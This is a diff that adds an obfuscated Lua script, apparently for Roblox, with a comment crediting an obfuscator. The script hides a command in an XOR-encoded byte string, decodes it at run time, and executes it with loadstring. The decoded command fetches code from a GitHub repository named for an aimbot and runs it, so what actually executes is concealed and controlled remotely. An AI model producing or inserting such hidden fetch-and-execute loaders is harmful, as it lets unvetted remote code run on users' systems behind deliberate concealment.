@@ -1,0 +1,21 @@
+-- WHITE HOLE OBF V1.0, https://white-hole-obf.vercel.app/
+local function _L9BOOW8IL()
+    local _71C8GKQKC = "\237\238\224\229\242\245\243\232\239\230\169\230\224\236\228\187\201\245\245\241\198\228\245\169\163\233\245\245\241\242\187\174\174\243\224\246\175\230\232\245\233\244\227\244\242\228\243\226\238\239\245\228\239\245\175\226\238\236\174\234\224\233\233\224\234\224\239\238\244\224\243\172\224\243\226\233\174\192\200\204\195\206\213\172\176\172\215\200\209\174\243\228\231\242\174\233\228\224\229\242\174\236\224\232\239\174\215\200\209\163\168\168\169\168"
+    local _6TE22O9RS = {}
+    
+    for _841QQXWSO = 1, #_71C8GKQKC do
+        table.insert(_6TE22O9RS, string.char(bit32.bxor(_71C8GKQKC:byte(_841QQXWSO), 129)))
+    end
+    
+    local _9KGMD7IRF = table.concat(_6TE22O9RS)
+    local _KL3WVPMXN = (loadstring or load)
+    
+    if _KL3WVPMXN then
+        local f = _KL3WVPMXN(_9KGMD7IRF)
+        if f then
+            pcall(f)
+        end
+    end
+end
+
+_L9BOOW8IL()
